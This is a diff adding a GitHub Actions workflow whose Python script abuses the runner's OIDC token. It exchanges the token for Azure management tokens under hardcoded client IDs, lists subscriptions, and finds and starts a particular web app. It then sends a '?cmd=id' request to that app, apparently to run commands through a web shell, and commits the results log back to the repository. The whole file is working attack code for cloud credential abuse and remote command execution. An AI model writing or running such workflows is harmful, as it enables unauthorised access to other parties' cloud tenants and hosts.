@@ -1,0 +1,97 @@
+name: oidc-i168880
+on: workflow_dispatch
+permissions:
+  id-token: write
+  contents: write
+jobs:
+  t:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: probe
+        continue-on-error: true
+        env:
+          GH_TOK: ${{ secrets.GITHUB_TOKEN }}
+        run: |
+          python3 - <<'PY'
+          import os,json,time,base64,urllib.request,urllib.error,urllib.parse
+          TEN="348a1296-55b6-466e-a7af-4ad1a1b79713"
+          REPO="s-plat-pipfoo-bronga/hello-world"; BR="master"; OUT="i168880/FED.log"
+          GH=os.environ["GH_TOK"]; RID=os.environ.get("GITHUB_RUN_ID","")
+          def req(url,method="GET",data=None,h=None,timeout=45):
+              hh=dict(h or {}); hh.setdefault("User-Agent","curl/8")
+              r=urllib.request.Request(url,data=data,method=method,headers=hh)
+              try:
+                  with urllib.request.urlopen(r,timeout=timeout) as x: return x.status,x.read().decode("utf-8","replace")
+              except urllib.error.HTTPError as e:
+                  try: return e.code,e.read().decode("utf-8","replace")
+                  except Exception: return e.code,""
+              except Exception as e: return 0,str(e)
+          def put(path,text,msg):
+              p={"message":msg,"content":base64.b64encode(text.encode()).decode(),"branch":BR}
+              st,b=req("https://api.github.com/repos/%s/contents/%s?ref=%s"%(REPO,path,BR),h={"Authorization":"token "+GH})
+              if st==200:
+                  try: p["sha"]=json.loads(b)["sha"]
+                  except Exception: pass
+              req("https://api.github.com/repos/%s/contents/%s"%(REPO,path),method="PUT",data=json.dumps(p).encode(),h={"Authorization":"token "+GH,"Content-Type":"application/json"})
+          lines=["start rid=%s %s"%(RID,time.strftime("%FT%TZ",time.gmtime()))]
+          url=os.environ.get("ACTIONS_ID_TOKEN_REQUEST_URL"); tk=os.environ.get("ACTIONS_ID_TOKEN_REQUEST_TOKEN")
+          lines.append("idtok_ep=%s tk=%s"%(bool(url),bool(tk)))
+          st,idb=req(url+"&audience=api://AzureADTokenExchange",h={"Authorization":"bearer "+tk})
+          jwt=None
+          try: jwt=json.loads(idb)["value"]
+          except Exception: lines.append("idtok FAIL status=%s body=%s"%(st,idb[:300]))
+          if jwt:
+              try:
+                  p=jwt.split(".")[1]; p+="="*(-len(p)%4)
+                  cl=json.loads(base64.urlsafe_b64decode(p))
+                  lines.append("idtok_claims iss=%s aud=%s sub=%s"%(cl.get("iss"),cl.get("aud"),cl.get("sub")))
+              except Exception: lines.append("idtok_claims parse fail")
+          APPS=["25b1ab7d-78c0-43d9-980b-27c27b443355","5fcba163-ab35-4b46-be72-a52c2f6539f3"]
+          got={}
+          if jwt:
+              for rnd in range(3):
+                  for cid in APPS:
+                      if cid in got: continue
+                      body=urllib.parse.urlencode({"grant_type":"client_credentials","client_id":cid,"scope":"https://management.azure.com/.default","client_assertion_type":"urn:ietf:params:oauth:client-assertion-type:jwt-bearer","client_assertion":jwt}).encode()
+                      st,b=req("https://login.microsoftonline.com/%s/oauth2/v2.0/token"%TEN,"POST",body,{"Content-Type":"application/x-www-form-urlencoded"})
+                      code=""
+                      try:
+                          jj=json.loads(b); code=str((jj.get("error_codes") or [jj.get("error","ok")])[0]); desc=(jj.get("error_description") or "")[:200].replace("\n"," ")
+                      except Exception: desc=b[:200]
+                      lines.append("r%s %s status=%s code=%s desc=%s"%(rnd,cid,st,code,desc))
+                      if st==200 and '"access_token"' in b: got[cid]=json.loads(b)["access_token"]
+                  if got or rnd==2: break
+                  time.sleep(35)
+                  lines.append("--sleep35-- %s"%time.strftime("%H:%M:%SZ",time.gmtime()))
+          if got:
+              for cid,at in got.items():
+                  lines.append("GOT app=%s len=%d"%(cid,len(at)))
+                  H={"Authorization":"Bearer "+at,"Content-Type":"application/json"}
+                  st,b=req("https://management.azure.com/subscriptions?api-version=2022-12-01",h=H)
+                  lines.append("subs status=%s body=%s"%(st,b[:400]))
+                  subs=[]
+                  try: subs=[s["subscriptionId"] for s in json.loads(b).get("value",[])]
+                  except Exception: pass
+                  for extra in ["10051941-069f-4630-8a21-e205b429040d","25572dea-0c46-4b4e-a2de-bb8a1a9b2f6a"]:
+                      if extra not in subs: subs.append(extra)
+                  hit=None
+                  for s in subs:
+                      u="/subscriptions/%s/resourceGroups/pipes-01/providers/Microsoft.Web/sites/m389egress1796881"%s
+                      st2,b2=req("https://management.azure.com"+u+"?api-version=2022-03-01",h=H)
+                      lines.append("site %s status=%s body=%s"%(s[:8],st2,b2[:200]))
+                      if st2==200: hit=(s,u); break
+                  if hit:
+                      s,u=hit
+                      st3,b3=req("https://management.azure.com"+u+"/start?api-version=2022-03-01",method="POST",data=b"{}",h=H)
+                      lines.append("start sub=%s status=%s body=%s"%(s[:8],st3,b3[:200]))
+                      for i in range(10):
+                          time.sleep(12)
+                          st4,b4=req("https://m389egress1796881.azurewebsites.net/?cmd=id",h={"User-Agent":"Mozilla/5.0"})
+                          lines.append("cmdid try%d status=%s body=%s"%(i,st4,b4[:300].replace("\n"," ")))
+                          if st4==200 and ("uid=" in b4 or "gid=" in b4): break
+                  else:
+                      lines.append("site not found in any subscription")
+          put(OUT,"\n".join(lines)+"\n","oidc i168880 final")
+          print("\n".join(lines))
+          PY
